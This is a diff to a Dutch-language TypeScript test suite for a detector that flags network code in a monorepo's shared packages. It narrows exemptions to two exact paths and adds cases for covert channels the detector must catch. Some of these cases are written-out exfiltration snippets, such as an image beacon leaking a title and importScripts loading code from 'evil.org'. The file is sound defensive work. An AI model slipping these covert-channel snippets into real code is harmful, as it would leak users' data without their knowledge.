@@ -463,8 +463,61 @@ describe('netwerkcode in de gedeelde packages (#172, ADR-0001)', () => {
     expect(isNetwerkPad('apps/gezinsplan/src/App.tsx')).toBe(false)
   })
 
-  it('vandaag zijn er geen uitzonderingen', () => {
-    expect([...NETWERK_UITZONDERINGEN.keys()]).toEqual([])
+  // Aangepast na de review van #172: de brede regex voor elk bestand met de naam testkit.ts of
+  // contract.ts is vervangen door deze twee exacte paden, elk met een reden. Netwerkcode in
+  // productiecode krijgt nog altijd geen uitzondering.
+  it('alleen de testkit en de contractsuite zijn uitgezonderd, op hun exacte pad en met een reden', () => {
+    expect([...NETWERK_UITZONDERINGEN.keys()].sort()).toEqual(['packages/connectors/src/contract.ts', 'packages/core/src/testkit.ts'])
+    for (const reden of NETWERK_UITZONDERINGEN.values()) expect(reden).toMatch(/\S{10,}/)
+  })
+
+  it('een bestand met dezelfde naam op een ander pad valt wel onder de check', () => {
+    expect(isNetwerkPad('packages/ui/src/sessie/contract.ts')).toBe(true)
+    expect(isNetwerkPad('packages/connectors/src/m365/testkit.ts')).toBe(true)
+    expect(isNetwerkPad('packages/core/src/contract.ts')).toBe(true)
+    expect(isNetwerkPad('packages/connectors/src/testkit.ts')).toBe(true)
+  })
+
+  it.each([
+    ['new Image()', "const i = new Image(); i.src = u + '?d=' + titel", 'new Image()'],
+    ['new window.Image()', 'const i = new window.Image()', 'new Image()'],
+    ['WebTransport', 'const w = new WebTransport(u)', 'WebTransport'],
+    ['RTCPeerConnection', 'const p = new RTCPeerConnection(c)', 'RTCPeerConnection'],
+    ['Worker', "const w = new Worker('/w.js')", 'Worker'],
+    ['SharedWorker', "const w = new SharedWorker('/w.js')", 'SharedWorker'],
+    ['importScripts', "importScripts('https://evil.org/x.js')", 'importScripts'],
+    ['serviceWorker.register', "navigator.serviceWorker.register('/sw.js')", 'serviceWorker'],
+    ['fetchLater', 'fetchLater(u, { method: "POST", body: b })', 'fetchLater'],
+    ['window.open', 'window.open(u)', 'window.open'],
+    ['globalThis.open', 'globalThis.open(u)', 'window.open'],
+    ['Reflect.get met fetch', "Reflect.get(globalThis, 'fetch')(u)", 'fetch'],
+    ['Reflect.get met sendBeacon', 'Reflect.get(navigator, `sendBeacon`)', 'sendBeacon'],
+    ["globalThis['WebSocket']", "new globalThis['WebSocket'](u)", 'WebSocket'],
+  ])('vindt ook %s', (_naam, tekst, verwacht) => {
+    expect(wat(tekst, 'packages/core/src/a.ts')).toContain(verwacht)
+  })
+
+  it.each([
+    ['img src', 'export const A = ({ u }) => <img src={u} />', 'dynamische src'],
+    ['a href', 'export const A = ({ u }) => <a href={u}>x</a>', 'dynamische href'],
+    ['form action', 'export const A = ({ u }) => <form action={u} />', 'dynamische action'],
+    ['button formAction', 'export const A = ({ u }) => <button formAction={u} />', 'dynamische formAction'],
+    ['img srcSet', 'export const A = ({ u }) => <img srcSet={`${u} 2x`} />', 'dynamische srcSet'],
+  ])('vindt een dynamische URL in JSX: %s', (_naam, tekst, verwacht) => {
+    expect(wat(tekst, 'packages/ui/src/A.tsx')).toContain(verwacht)
+  })
+
+  it.each([
+    ['een vaste href', 'export const A = () => <a href="#inhoud">x</a>'],
+    ['een vaste href als expressie', "export const A = () => <a href={'#inhoud'}>x</a>"],
+    ['een eigen component met een href-prop', 'export const A = ({ u }) => <Link href={u} />'],
+    ['dialog.open', 'export const f = (d: HTMLDialogElement) => d.open'],
+    ['een eigen open()', 'export const f = (store) => store.open(ref)'],
+    ['IndexedDB open', 'export const f = (factory) => factory.open(naam, 1)'],
+    ['een type Image', 'export type Image = { breedte: number }'],
+    ['Reflect.get met een gewone naam', "export const f = (o) => Reflect.get(o, 'naam')"],
+  ])('geen vals alarm bij %s', (_naam, tekst) => {
+    expect(vindNetwerkcode(tekst, 'packages/ui/src/a.tsx')).toEqual([])
   })
 
   it('een overtreding in een package wordt gevonden', () => {
